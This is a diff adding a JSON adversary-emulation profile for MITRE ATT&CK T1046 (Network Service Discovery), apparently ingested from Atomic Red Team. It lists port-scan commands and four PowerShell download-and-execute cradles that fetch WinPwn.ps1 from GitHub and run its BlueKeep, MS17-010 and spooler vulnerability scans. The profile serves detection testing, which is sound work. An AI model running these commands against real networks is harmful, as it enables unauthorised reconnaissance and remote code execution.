@@ -1,0 +1,95 @@
+{
+  "profile_id": "profile_t1046",
+  "name": "T1046: Network Service Discovery",
+  "tactical_phase": "Discovery",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1046.",
+  "technique_ids": [
+    "T1046"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "Port Scan NMap for Windows",
+      "auto_generated_guid": "d696a3cb-d7a8-4976-8eb5-5af4abf2e3df",
+      "executor": "powershell",
+      "command": "nmap #{host_to_scan}"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "Port Scan using python",
+      "auto_generated_guid": "6ca45b04-9f15-4424-b9d3-84a217285a5c",
+      "executor": "powershell",
+      "command": "python \"#{filename}\" -i #{host_ip}\n"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "WinPwn - spoolvulnscan",
+      "auto_generated_guid": "54574908-f1de-4356-9021-8053dd57439a",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nspoolvulnscan -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "WinPwn - MS17-10",
+      "auto_generated_guid": "97585b04-5be2-40e9-8c31-82157b8af2d6",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nMS17-10 -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "WinPwn - bluekeep",
+      "auto_generated_guid": "1cca5640-32a9-46e6-b8e0-fabbe2384a73",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nbluekeep -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "WinPwn - fruit",
+      "auto_generated_guid": "bb037826-cbe8-4a41-93ea-b94059d6bb98",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nfruit -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "Port-Scanning /24 Subnet with PowerShell",
+      "auto_generated_guid": "05df2a79-dba6-4088-a804-9ca0802ca8e4",
+      "executor": "powershell",
+      "command": "$ipAddr = \"#{ip_address}\"\nif ($ipAddr -like \"*,*\") {\n    $ip_list = $ipAddr -split \",\"\n    $ip_list = $ip_list.ForEach({ $_.Trim() })\n    Write-Host \"[i] IP Address List: $ip_list\"\n\n    $ports = #{port_list}\n\n    foreach ($ip in $ip_list) {\n        foreach ($port in $ports) {\n            Write-Host \"[i] Establishing connection to: $ip : $port\"\n            try {\n                $tcp = New-Object Net.Sockets.TcpClient\n                $tcp.ConnectAsync($ip, $port).Wait(#{timeout_ms}) | Out-Null\n            } catch {}\n            if ($tcp.Connected) {\n                $tcp.Close()\n                Write-Host \"Port $port is open on $ip\"\n            }\n        }\n    }\n} elseif ($ipAddr -notlike \"*,*\") {\n    if ($ipAddr -eq \"\") {\n        # Assumes the \"primary\" interface is shown at the top\n        $interface = Get-NetIPInterface -AddressFamily IPv4 -ConnectionState Connected | Select-Object -ExpandProperty InterfaceAlias -First 1\n        Write-Host \"[i] Using Interface $interface\"\n        $ipAddr = Get-NetIPAddress -AddressFamily IPv4 -InterfaceAlias $interface | Select-Object -ExpandProperty IPAddress\n    }\n    Write-Host \"[i] Base IP-Address for Subnet: $ipAddr\"\n    $subnetSubstring = $ipAddr.Substring(0, $ipAddr.LastIndexOf('.') + 1)\n    # Always assumes /24 subnet\n    Write-Host \"[i] Assuming /24 subnet. scanning $subnetSubstring'1' to $subnetSubstring'254'\"\n\n    $ports = #{port_list}\n    $subnetIPs = 1..254 | ForEach-Object { \"$subnetSubstring$_\" }\n\n    foreach ($ip in $subnetIPs) {\n        foreach ($port in $ports) {\n            try {\n                $tcp = New-Object Net.Sockets.TcpClient\n                $tcp.ConnectAsync($ip, $port).Wait(#{timeout_ms}) | Out-Null\n            } catch {}\n            if ($tcp.Connected) {\n                $tcp.Close()\n                Write-Host \"Port $port is open on $ip\"\n            }\n        }\n    }\n} else {\n    Write-Host \"[Error] Invalid Inputs\"\n    exit 1\n}"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "Remote Desktop Services Discovery via PowerShell",
+      "auto_generated_guid": "9e55750e-4cbf-4013-9627-e9a045b541bf",
+      "executor": "powershell",
+      "command": "Get-Service -Name \"Remote Desktop Services\", \"Remote Desktop Configuration\"\n"
+    },
+    {
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "name": "Windows - Port Scan using RustScan (Port list)",
+      "auto_generated_guid": "32c268dd-96a7-4530-817c-848534a39d09",
+      "executor": "powershell",
+      "command": "& \"#{rustscan_path}\" -a #{host_to_scan} --greppable -p #{port_list}\n"
+    }
+  ]
+}
